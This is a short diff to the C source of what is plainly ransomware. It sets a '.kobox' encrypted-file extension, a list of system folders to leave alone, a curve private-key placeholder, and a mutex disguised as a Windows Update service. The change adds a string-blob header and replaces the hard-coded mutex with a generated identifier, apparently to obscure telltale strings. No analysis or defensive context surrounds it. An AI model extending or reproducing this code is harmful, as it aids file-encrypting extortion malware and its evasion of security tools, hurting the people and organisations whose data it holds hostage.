@@ -15,6 +15,7 @@
 #include "queue.h"
 #include "args.h"
 #include "identity.h"
+#include "strblob.h"
 
 #pragma comment(lib, "iphlpapi.lib")
 #pragma comment(lib, "netapi32.lib")
@@ -42,7 +43,7 @@ static const WCHAR* black[] = { L"Windows", L"Windows.old", L"Tor Browser", L"In
 
 static BYTE m_priv[32] = "curvpatternxxxxxxxxxxxxxxxxxxxx";
 
-#define VERSION_MUTEX "WUService_2f91ad"
+#define VERSION_MUTEX ID_MUTEX
 
 #define RANSOM_EXT L".kobox"
 #define RANSOM_EXT_LEN (sizeof(RANSOM_EXT)/sizeof(WCHAR) - 1)
